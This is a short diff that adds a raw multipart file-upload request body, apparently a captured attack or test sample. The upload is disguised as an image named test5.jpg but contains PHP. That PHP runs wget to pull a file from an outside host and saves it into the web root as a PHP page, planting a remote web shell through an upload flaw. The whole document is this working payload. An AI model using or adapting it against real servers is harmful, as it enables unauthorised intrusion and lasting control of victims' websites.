@@ -1,0 +1,9 @@
+--53fcaffab5eff12156a02c93c4baa37c
+Content-Disposition: form-data; name="file1"; filename="test5.jpg"
+Content-Type: image/png
+Expires: 0
+
+<?php
+print `wget http://www.goodcall.kr/UploadFileData/admin.txt -O /var/www/html/admin/se2/demo2.php`
+?>
+--53fcaffab5eff12156a02c93c4baa37c--
